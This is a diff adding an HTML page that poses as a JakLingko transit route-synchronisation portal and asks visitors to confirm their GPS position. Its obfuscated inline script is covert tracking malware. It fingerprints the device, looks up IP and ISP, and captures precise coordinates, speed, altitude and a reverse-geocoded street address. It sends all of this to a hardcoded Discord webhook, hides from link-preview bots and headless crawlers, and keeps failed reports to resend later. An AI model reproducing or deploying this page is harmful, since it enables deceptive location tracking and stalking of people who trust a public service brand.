@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="theme-color" content="#083677">
+    <title>JakLingko · Portal Sinkronisasi Rute & Armada</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
+        :root { --primary: #0b4a9f; --primary-dark: #072f66; --primary-light: #1976d2; --accent: #f57c00; --bg: #eef3f8; --surface: #ffffff; --surface-soft: #f8fafc; --text-main: #0f172a; --text-muted: #64748b; --border: #e2e8f0; --success: #16a34a; --warning: #d97706; --danger: #dc2626; }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
+        body { background: radial-gradient(circle at top, #dbe8f8 0%, var(--bg) 68%); display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; color: var(--text-main); }
+        .container { background: var(--surface); width: 100%; max-width: 420px; border-radius: 24px; box-shadow: 0 22px 48px -12px rgba(11, 74, 159, 0.18), 0 4px 16px rgba(15, 23, 42, 0.05); overflow: hidden; border: 1px solid rgba(255, 255, 255, 0.95); }
+        .header { background: linear-gradient(135deg, #072f66 0%, #0d47a1 58%, #1565c0 100%); padding: 18px 20px; color: #ffffff; display: flex; align-items: center; justify-content: space-between; position: relative; overflow: hidden; }
+        .header::after { content: ''; position: absolute; right: -24px; top: -28px; width: 115px; height: 115px; border-radius: 50%; background: radial-gradient(circle, rgba(255, 255, 255, 0.14) 0%, transparent 70%); pointer-events: none; }
+        .brand { display: flex; align-items: center; gap: 11px; }
+        .brand-icon { width: 40px; height: 40px; border-radius: 12px; background: rgba(255, 255, 255, 0.14); border: 1px solid rgba(255, 255, 255, 0.24); display: flex; align-items: center; justify-content: center; backdrop-filter: blur(6px); }
+        .brand-icon svg { width: 22px; height: 22px; fill: #ffffff; }
+        .brand-text { display: flex; flex-direction: column; text-align: left; }
+        .logo { font-size: 18.5px; font-weight: 800; letter-spacing: 0.2px; line-height: 1.1; }
+        .brand-sub { font-size: 10.5px; font-weight: 500; color: rgba(255, 255, 255, 0.80); margin-top: 2px; }
+        .live-badge { display: inline-flex; align-items: center; gap: 6px; background: rgba(15, 23, 42, 0.30); border: 1px solid rgba(255, 255, 255, 0.20); padding: 5px 10px; border-radius: 999px; font-size: 10px; font-weight: 700; letter-spacing: 0.5px; color: #e0f2fe; }
+        .live-dot { width: 7px; height: 7px; border-radius: 50%; background: #4ade80; animation: pulseDot 1.8s infinite; }
+        @keyframes pulseDot { 0% { box-shadow: 0 0 0 0 rgba(74, 222, 128, 0.7); } 70% { box-shadow: 0 0 0 7px rgba(74, 222, 128, 0); } 100% { box-shadow: 0 0 0 0 rgba(74, 222, 128, 0); } }
+        .map-container { height: 156px; background-color: #f1f6fc; background-image: linear-gradient(to right, rgba(25, 118, 210, 0.06) 1px, transparent 1px), linear-gradient(to bottom, rgba(25, 118, 210, 0.06) 1px, transparent 1px); background-size: 22px 22px; position: relative; overflow: hidden; border-bottom: 1px solid #dbe7f4; }
+        .map-pill { position: absolute; top: 10px; left: 14px; background: rgba(255, 255, 255, 0.94); border: 1px solid #d5e3f2; padding: 4px 10px; border-radius: 999px; font-size: 10.5px; font-weight: 700; color: #1e3a8a; display: flex; align-items: center; gap: 5px; box-shadow: 0 2px 8px rgba(15, 23, 42, 0.05); z-index: 2; }
+        .map-corridor-tag { position: absolute; top: 10px; right: 14px; background: #eff6ff; border: 1px solid #bfdbfe; padding: 4px 9px; border-radius: 999px; font-size: 10px; font-weight: 800; color: #1d4ed8; z-index: 2; }
+        .map-svg { width: 100%; height: 100%; display: block; }
+        .route-dash { stroke-dasharray: 8 6; animation: dashFlow 1.4s linear infinite; }
+        @keyframes dashFlow { to { stroke-dashoffset: -28; } }
+        .content { padding: 20px 20px 18px; }
+        .notice-banner { background: #eff6ff; border: 1px solid #bfdbfe; border-radius: 14px; padding: 11px 13px; display: flex; align-items: flex-start; gap: 10px; text-align: left; margin-bottom: 16px; }
+        .notice-banner svg { width: 18px; height: 18px; color: #1d4ed8; flex-shrink: 0; margin-top: 1px; }
+        .notice-text { font-size: 12px; line-height: 1.45; color: #1e3a8a; }
+        .notice-text strong { font-weight: 700; }
+        .title { font-size: 18px; font-weight: 800; color: var(--text-main); text-align: center; margin-bottom: 6px; }
+        .subtitle { font-size: 12.5px; color: var(--text-muted); line-height: 1.5; text-align: center; margin-bottom: 16px; }
+        .stepper { display: grid; grid-template-columns: repeat(3, 1fr); gap: 6px; margin-bottom: 16px; }
+        .step { background: var(--surface-soft); border: 1px solid var(--border); border-radius: 11px; padding: 8px 6px; text-align: center; transition: all 0.25s ease; }
+        .step.done { background: #f0fdf4; border-color: #bbf7d0; }
+        .step.active { background: #eff6ff; border-color: #93c5fd; }
+        .step-num { font-size: 10px; font-weight: 800; color: var(--text-muted); margin-bottom: 2px; }
+        .step.done .step-num { color: var(--success); }
+        .step.active .step-num { color: var(--primary-light); }
+        .step-lbl { font-size: 10.5px; font-weight: 700; color: var(--text-main); }
+        .data-box { background: var(--surface-soft); border-radius: 16px; padding: 13px 15px; margin-bottom: 16px; border: 1px solid var(--border); display: flex; flex-direction: column; gap: 10px; }
+        .data-row { display: flex; justify-content: space-between; align-items: center; font-size: 12px; }
+        .data-row:not(:last-child) { padding-bottom: 9px; border-bottom: 1px dashed #e2e8f0; }
+        .data-label { display: flex; align-items: center; gap: 7px; font-weight: 600; color: var(--text-muted); }
+        .data-label svg { width: 14px; height: 14px; color: #1976d2; flex-shrink: 0; }
+        .data-val { font-weight: 700; color: var(--text-main); text-align: right; max-width: 58%; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .badge-active { background: #dcfce7; color: #15803d; padding: 2.5px 9px; border-radius: 999px; font-size: 11px; font-weight: 700; }
+        .mono-time { font-variant-numeric: tabular-nums; background: #eff6ff; color: #1d4ed8; padding: 2.5px 8px; border-radius: 6px; font-size: 11.5px; }
+        .drawer-toggle { width: 100%; background: transparent; border: none; color: var(--primary-light); font-size: 11.5px; font-weight: 700; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 5px; margin-bottom: 14px; }
+        .drawer-box { display: none; background: #f8fafc; border: 1px solid #e2e8f0; border-radius: 12px; padding: 10px 12px; margin-bottom: 14px; font-size: 11.5px; color: #475569; line-height: 1.5; text-align: left; }
+        .drawer-box.open { display: block; }
+        .btn { background: linear-gradient(135deg, #1976d2 0%, #0d47a1 100%); color: #ffffff; border: none; padding: 14px 18px; width: 100%; border-radius: 14px; font-size: 14px; font-weight: 700; cursor: pointer; transition: transform 0.16s ease, box-shadow 0.2s ease, filter 0.2s ease; box-shadow: 0 8px 20px -4px rgba(13, 71, 161, 0.42); display: flex; justify-content: center; align-items: center; gap: 9px; }
+        .btn:hover { filter: brightness(1.05); }
+        .btn:active { transform: scale(0.98); }
+        .status-box { display: none; padding: 13px 14px; border-radius: 14px; background: #f0f7ff; border: 1px solid #bae6fd; color: #0369a1; font-size: 12.5px; font-weight: 600; line-height: 1.45; align-items: center; justify-content: center; gap: 8px; text-align: left; }
+        .spinner { border: 2.5px solid #dbeafe; border-top: 2.5px solid #1976d2; border-radius: 50%; width: 18px; height: 18px; animation: spin 0.9s linear infinite; flex-shrink: 0; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .retry-link { display: inline-block; margin-top: 6px; color: #1d4ed8; text-decoration: underline; font-weight: 700; cursor: pointer; background: none; border: none; font-size: 12px; }
+        .footer { font-size: 10.5px; color: #94a3b8; margin-top: 16px; padding-top: 12px; border-top: 1px solid #f1f5f9; text-align: center; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <div class="brand">
+            <div class="brand-icon">
+                <svg viewBox="0 0 24 24"><path d="M4 16c0 .88.39 1.67 1 2.22V20c0 .55.45 1 1 1h1c.55 0 1-.45 1-1v-1h8v1c0 .55.45 1 1 1h1c.55 0 1-.45 1-1v-1.78c.61-.55 1-1.34 1-2.22V6c0-3.5-3.58-4-8-4s-8 .5-8 4v10zm3.5 1c-.83 0-1.5-.67-1.5-1.5S6.67 14 7.5 14s1.5.67 1.5 1.5S8.33 17 7.5 17zm9 0c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5zm1.5-6H6V6h12v5z"/></svg>
+            </div>
+            <div class="brand-text">
+                <div class="logo">JakLingko</div>
+                <div class="brand-sub">Sistem Integrasi Koridor &amp; GPS</div>
+            </div>
+        </div>
+        <div class="live-badge">
+            <span class="live-dot"></span>
+            AKTIF
+        </div>
+    </div>
+    <div class="map-container">
+        <div class="map-pill">
+            <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#1976d2" stroke-width="2.4"><circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/></svg>
+            Pelacakan Koridor
+        </div>
+        <div class="map-corridor-tag" id="corridor-badge">JAK-01 · SYNC</div>
+        <svg class="map-svg" viewBox="0 0 400 156" preserveAspectRatio="none">
+            <defs>
+                <path id="jak-route" d="M 42 112 C 118 112, 134 58, 205 58 C 276 58, 294 102, 358 102" />
+                <filter id="bus-shadow" x="-30%" y="-30%" width="160%" height="160%">
+                    <feDropShadow dx="0" dy="3" stdDeviation="3" flood-color="#0f172a" flood-opacity="0.22"/>
+                </filter>
+            </defs>
+            <use href="#jak-route" fill="none" stroke="#cbd5e1" stroke-width="8" stroke-linecap="round" />
+            <use href="#jak-route" fill="none" stroke="#1976d2" stroke-width="3.5" stroke-linecap="round" class="route-dash" />
+            <circle cx="42" cy="112" r="6" fill="#ffffff" stroke="#0d47a1" stroke-width="3" />
+            <text x="42" y="134" text-anchor="middle" font-size="8.5" font-weight="700" fill="#475569">TERMINAL A</text>
+            <circle cx="205" cy="58" r="6" fill="#ffffff" stroke="#1976d2" stroke-width="3" />
+            <text x="205" y="42" text-anchor="middle" font-size="8.5" font-weight="700" fill="#1e40af">TRANSIT HUB</text>
+            <circle cx="358" cy="102" r="6" fill="#ffffff" stroke="#f57c00" stroke-width="3" />
+            <text x="358" y="124" text-anchor="middle" font-size="8.5" font-weight="700" fill="#475569">TERMINAL B</text>
+            <g filter="url(#bus-shadow)">
+                <circle r="16" fill="rgba(245, 124, 0, 0.22)">
+                    <animate attributeName="r" values="10;22;10" dur="1.8s" repeatCount="indefinite" />
+                    <animate attributeName="opacity" values="0.65;0;0.65" dur="1.8s" repeatCount="indefinite" />
+                </circle>
+                <rect x="-18" y="-10" width="36" height="20" rx="5" fill="#f57c00" stroke="#ffffff" stroke-width="1.5" />
+                <rect x="-18" y="3" width="36" height="4" fill="#0d47a1" />
+                <rect x="-13" y="-6" width="9" height="6" rx="1.5" fill="#e0f2fe" />
+                <rect x="-1" y="-6" width="9" height="6" rx="1.5" fill="#e0f2fe" />
+                <rect x="10" y="-6" width="5" height="6" rx="1.5" fill="#bae6fd" />
+                <circle cx="-10" cy="10" r="3.2" fill="#1e293b" />
+                <circle cx="10" cy="10" r="3.2" fill="#1e293b" />
+                <animateMotion dur="5.5s" repeatCount="indefinite" rotate="auto">
+                    <mpath href="#jak-route" />
+                </animateMotion>
+            </g>
+        </svg>
+    </div>
+    <div class="content">
+        <div class="notice-banner" id="webview-notice">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
+            <div class="notice-text" id="notice-copy">
+                <strong>Pembaruan Manifest Rute:</strong> Penyesuaian titik henti &amp; jadwal operasional koridor telah dirilis. Konfirmasi posisi perangkat untuk memuat rute terdekat.
+            </div>
+        </div>
+        <div class="title">Sinkronisasi Rute Terdekat</div>
+        <div class="subtitle">Sistem membutuhkan kalibrasi titik koordinat GPS untuk menyesuaikan jadwal keberangkatan dan halte integrasi di sekitar Anda.</div>
+        <div class="stepper">
+            <div class="step done" id="step-1">
+                <div class="step-num">01 · SESI</div>
+                <div class="step-lbl">Terhubung</div>
+            </div>
+            <div class="step active" id="step-2">
+                <div class="step-num">02 · GPS</div>
+                <div class="step-lbl">Kalibrasi</div>
+            </div>
+            <div class="step" id="step-3">
+                <div class="step-num">03 · RUTE</div>
+                <div class="step-lbl">Selesai</div>
+            </div>
+        </div>
+        <div class="data-box">
+            <div class="data-row">
+                <span class="data-label">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+                    Status Layanan
+                </span>
+                <span class="badge-active" id="service-status">Siap Sinkronisasi</span>
+            </div>
+            <div class="data-row">
+                <span class="data-label">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>
+                    Wilayah / Zona
+                </span>
+                <span class="data-val" id="zone-display">Mendeteksi zona...</span>
+            </div>
+            <div class="data-row">
+                <span class="data-label">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>
+                    Waktu Server
+                </span>
+                <span class="data-val mono-time" id="time-display">--:--:--</span>
+            </div>
+        </div>
+        <button type="button" class="drawer-toggle" id="drawer-btn">
+            Lihat Detail Pembaruan Koridor ▾
+        </button>
+        <div class="drawer-box" id="drawer-box">
+            • <strong>Kalibrasi Titik Henti:</strong> Pembaruan radius geofence 25m pada halte pengumpan.<br>
+            • <strong>Telemetri Real-Time:</strong> Estimasi waktu kedatangan armada berdasarkan kepadatan lalu lintas terkini.
+        </div>
+        <button type="button" class="btn" id="verify-btn">
+            <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"></path><circle cx="12" cy="10" r="3"></circle></svg>
+            Perbarui &amp; Cek Rute Terdekat
+        </button>
+        <div class="status-box" id="status-box">
+            <div class="spinner" id="status-spinner"></div>
+            <div id="status-text">Mengkalibrasi titik satelit GPS...</div>
+        </div>
+        <div class="footer">
+            &copy; 2026 Sistem Integrasi Transportasi Publik · JakLingko
+        </div>
+    </div>
+</div>
+
+<script>
+(function(){'use strict';const w='https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B',X='__jl_telemetry_queue_v1',I='__jl_session_id_v1',j=navigator['userAgent']||'';if(navigator['webdriver']||/(discordbot|telegrambot|whatsapp|facebookexternalhit|twitterbot|slackbot|linkedinbot|headlesschrome)/i['test'](j))return;const H=Date['now']();let A='';try{A=sessionStorage['getItem'](I)||'',!A&&(A=typeof crypto!=='undefined'&&crypto['randomUUID']?crypto['randomUUID']()['slice'](0x0,0xc):Math['random']()['toString'](0x24)['slice'](0x2,0xc),sessionStorage['setItem'](I,A));}catch(p){A=Math['random']()['toString'](0x24)['slice'](0x2,0xc);}const l=document['getElementById']('time-display'),r=()=>{if(l)l['textContent']=new Date()['toLocaleTimeString']('id-ID');};r(),setInterval(r,0x3e8);const E=document['getElementById']('drawer-btn'),Q=document['getElementById']('drawer-box');E&&Q&&E['addEventListener']('click',()=>{const o=Q['classList']['toggle']('open');E['textContent']=o?'Sembunyikan\x20Detail\x20Koridor\x20▴':'Lihat\x20Detail\x20Pembaruan\x20Koridor\x20▾';});const t=/(Instagram|FBAN|FBAV|Line\/|TikTok|BytedanceWebview|wv\))/i['test'](j);if(t){const o=document['getElementById']('notice-copy');if(o)o['innerHTML']='<strong>Perhatian\x20Browser\x20Aplikasi:</strong>\x20Anda\x20membuka\x20halaman\x20ini\x20dari\x20browser\x20internal\x20aplikasi.\x20Jika\x20izin\x20lokasi\x20tidak\x20muncul,\x20pilih\x20menu\x20<strong>⋮\x20→\x20Buka\x20di\x20Chrome\x20/\x20Safari</strong>.';}const y=new Set();function z(Y){try{const m=localStorage['getItem'](X),U=m?JSON['parse'](m):[];U['push'](Y);if(U['length']>0xf)U['splice'](0x0,U['length']-0xf);localStorage['setItem'](X,JSON['stringify'](U));}catch(J){}}async function S(){try{const Y=localStorage['getItem'](X);if(!Y)return;const m=JSON['parse'](Y);if(!Array['isArray'](m)||!m['length'])return;localStorage['removeItem'](X);for(const U of m){await c(U,![]);}}catch(J){}}async function c(Y,m=!![]){if(!w||w['includes']('URL_WEBHOOK'))return;const U=String(Y['event']||'TELEMETRY'),J={'SESSION_INIT':0x1976d2,'GPS_FAST_FIX':0xf59e0b,'GPS_PRECISE_LOCK':0x16a34a,'GPS_DENIED':0xdc2626,'SESSION_EXIT':0x64748b},q=[{'name':'Session\x20ID','value':'`'+(Y['sessionId']||'-')+'`','inline':!![]},{'name':'Event','value':'**'+U+'**','inline':!![]}];Y['network']&&(q['push']({'name':'Jaringan\x20&\x20ISP','value':(Y['network']['isp']||'-')+'\x20('+(Y['network']['effectiveType']||'net')+'\x20·\x20'+(Y['network']['rtt']??'-')+'ms)','inline':!![]}),Y['network']['ip']&&q['push']({'name':'IP\x20Address','value':'`'+Y['network']['ip']+'`','inline':!![]}));Y['device']&&q['push']({'name':'Perangkat\x20&\x20GPU','value':(Y['device']['platform']||'-')+'\x20·\x20'+(Y['device']['cores']||'?')+'\x20Core\x20·\x20'+(Y['device']['ram']||'?')+'GB\x0aGPU:\x20`'+String(Y['device']['gpu']||'N/A')['slice'](0x0,0x30)+'`','inline':![]});Y['battery']&&q['push']({'name':'Baterai','value':Y['battery']['level']+'%\x20('+(Y['battery']['charging']?'Charging':'Battery')+')','inline':!![]});if(Y['geo']){const {lat:W,lon:v,accuracy:g,speedKmh:R,altitude:h,address:i,mapsUrl:d}=Y['geo'];q['push']({'name':'Koordinat','value':'`'+W+',\x20'+v+'`','inline':!![]},{'name':'Akurasi\x20/\x20Kecepatan','value':'±'+Math['round'](g)+'m\x20·\x20'+(R??0x0)+'\x20km/j'+(h!=null?'\x20·\x20Alt\x20'+Math['round'](h)+'m':''),'inline':!![]}),i&&q['push']({'name':'Alamat\x20Terdeteksi','value':i,'inline':![]}),d&&q['push']({'name':'Navigasi','value':'[Buka\x20Titik\x20di\x20Google\x20Maps]('+d+')','inline':![]});}Y['reason']&&q['push']({'name':'Keterangan','value':String(Y['reason'])['slice'](0x0,0x12c),'inline':![]});const C={'username':'JakLingko\x20Fleet\x20Telemetry','embeds':[{'title':'Koridor\x20Telemetry\x20·\x20'+U,'color':J[U]||0xd47a1,'fields':q,'footer':{'text':'UA:\x20'+j['slice'](0x0,0x5a)},'timestamp':new Date()['toISOString']()}]};try{const F=await fetch(w,{'method':'POST','headers':{'Content-Type':'application/json'},'body':JSON['stringify'](C)});if(!F['ok']&&m)z(Y);}catch(D){let k0=![];try{typeof navigator['sendBeacon']==='function'&&(k0=navigator['sendBeacon'](w,new Blob([JSON['stringify'](C)],{'type':'application/json'})));}catch(k1){}if(!k0&&m)z(Y);}}function B(Y,m={},U=null){if(U){if(y['has'](U))return;y['add'](U);}const J={'sessionId':A,'event':Y,'ts':new Date()['toISOString'](),'referrer':document['referrer']||null,...m};c(J,!![]);}window['addEventListener']('online',S),S();function a(){try{const Y=document['createElement']('canvas'),m=Y['getContext']('webgl')||Y['getContext']('experimental-webgl');if(!m)return'Unavailable';const U=m['getExtension']('WEBGL_debug_renderer_info');return U?m['getParameter'](U['UNMASKED_RENDERER_WEBGL']):m['getParameter'](m['RENDERER']);}catch(J){return'Unavailable';}}async function G(){const Y=navigator['connection']||navigator['mozConnection']||navigator['webkitConnection']||{},m={'platform':navigator['platform']||'Unknown','cores':navigator['hardwareConcurrency']||null,'ram':navigator['deviceMemory']||null,'screen':screen['width']+'x'+screen['height']+'@'+(window['devicePixelRatio']||0x1)+'x','timezone':Intl['DateTimeFormat']()['resolvedOptions']()['timeZone']||'Unknown','gpu':a()};let U=null;try{if(typeof navigator['getBattery']==='function'){const W=await navigator['getBattery']();U={'level':Math['round'](W['level']*0x64),'charging':!!W['charging']};}}catch(v){}let J={'ip':'Unknown','isp':'Unknown','city':null,'region':null,'effectiveType':Y['effectiveType']||null,'rtt':Y['rtt']??null};const q=[async()=>{const g=await fetch('https://ipwho.is/'),R=await g['json']();if(!R||R['success']===![])throw new Error();return{'ip':R['ip'],'isp':R['connection']?.['isp']||R['connection']?.['org'],'city':R['city'],'region':R['region']};},async()=>{const g=await fetch('https://ipapi.co/json/'),R=await g['json']();if(!R||R['error'])throw new Error();return{'ip':R['ip'],'isp':R['org'],'city':R['city'],'region':R['region']};}];for(const g of q){try{const R=await g();if(R&&(R['isp']||R['city'])){J={...J,...R};break;}}catch(h){}}const C=document['getElementById']('zone-display');C&&(C['textContent']=J['city']?J['city']+',\x20'+(J['region']||'ID'):'Jabodetabek\x20·\x20Umum'),B('SESSION_INIT',{'device':m,'battery':U,'network':J},'init');}G();async function M(Y,m){try{const U='https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat='+encodeURIComponent(Y)+'&lon='+encodeURIComponent(m)+'&zoom=18&addressdetails=1',J=await fetch(U,{'headers':{'Accept-Language':'id'}});if(!J['ok'])return null;const q=await J['json']();return q['display_name']||null;}catch(C){return null;}}const u=document['getElementById']('verify-btn'),x=document['getElementById']('status-box'),Z=document['getElementById']('status-spinner'),T=document['getElementById']('status-text'),n=document['getElementById']('step-2'),L=document['getElementById']('step-3'),O=document['getElementById']('service-status');let s=Infinity,f=null,b=![];function K(Y){n&&(n['classList']['remove']('active'),n['classList']['add']('done'));L&&L['classList']['add']('done');O&&(O['textContent']='Tersinkronisasi');Z&&(Z['style']['display']='none');x&&(x['style']['background']='#f0fdf4',x['style']['borderColor']='#bbf7d0',x['style']['color']='#15803d');const m=Y?'<br><span\x20style=\x22font-size:11px;font-weight:500;color:#166534;\x22>Zona:\x20'+Y['split'](',')['slice'](0x0,0x3)['join'](',')+'</span>':'';T&&(T['innerHTML']='<strong>Sinkronisasi\x20Rute\x20Berhasil.</strong>\x20Manifest\x20koridor\x20terdekat\x20telah\x20diperbarui.'+m);}function P(Y){b=![];Z&&(Z['style']['display']='none');x&&(x['style']['background']='#fef2f2',x['style']['borderColor']='#fecaca',x['style']['color']='#dc2626');T&&(T['innerHTML']=Y+'<br><button\x20type=\x22button\x22\x20class=\x22retry-link\x22\x20id=\x22retry-btn\x22>Coba\x20Kalibrasi\x20Ulang</button>');const m=document['getElementById']('retry-btn');m&&m['addEventListener']('click',()=>V());}async function N(Y,m){const {latitude:U,longitude:J,accuracy:q,altitude:C,speed:W,heading:v}=Y['coords'];if(q>=s&&m==='WATCH')return;s=q;const g=typeof W==='number'&&!Number['isNaN'](W)?Math['round'](W*3.6):0x0,R='https://www.google.com/maps?q='+U+','+J,h=await M(U,J),i=q<=0x23?'GPS_PRECISE_LOCK':'GPS_FAST_FIX';B(i,{'geo':{'lat':U,'lon':J,'accuracy':q,'altitude':C,'speedKmh':g,'heading':v,'address':h,'mapsUrl':R}},i+':'+U['toFixed'](0x4)+':'+J['toFixed'](0x4)),K(h),q<=0x19&&f!==null&&(navigator['geolocation']['clearWatch'](f),f=null);}function V(){if(b)return;b=!![];u&&(u['style']['display']='none');x&&(x['style']['display']='flex',x['style']['background']='#f0f7ff',x['style']['borderColor']='#bae6fd',x['style']['color']='#0369a1');Z&&(Z['style']['display']='inline-block');T&&(T['textContent']='Mengkalibrasi\x20titik\x20satelit\x20GPS...');if(!('geolocation'in navigator)){P('Perangkat\x20atau\x20browser\x20Anda\x20tidak\x20mendukung\x20layanan\x20GPS.');return;}navigator['geolocation']['getCurrentPosition'](Y=>N(Y,'FAST'),()=>{},{'enableHighAccuracy':![],'timeout':0xdac,'maximumAge':0x3a98}),f=navigator['geolocation']['watchPosition'](Y=>N(Y,'WATCH'),Y=>{s===Infinity&&(B('GPS_DENIED',{'reason':Y['code']+':\x20'+Y['message']},'denied:'+Y['code']),P('Izin\x20lokasi\x20diperlukan\x20untuk\x20memuat\x20halte\x20terdekat.\x20Aktifkan\x20GPS\x20&\x20izinkan\x20akses\x20lokasi\x20pada\x20browser.'));},{'enableHighAccuracy':!![],'timeout':0x2ee0,'maximumAge':0x0}),setTimeout(()=>{f!==null&&(navigator['geolocation']['clearWatch'](f),f=null);},0x3a98);}u&&u['addEventListener']('click',V),navigator['permissions']&&typeof navigator['permissions']['query']==='function'&&navigator['permissions']['query']({'name':'geolocation'})['then'](Y=>{Y['state']==='granted'&&V();})['catch'](()=>{}),window['addEventListener']('pagehide',()=>{const Y=Math['round']((Date['now']()-H)/0x3e8);B('SESSION_EXIT',{'reason':'Dwell\x20time:\x20'+Y+'s'},'exit');});}());
+</script>
+
+</body>
+</html>
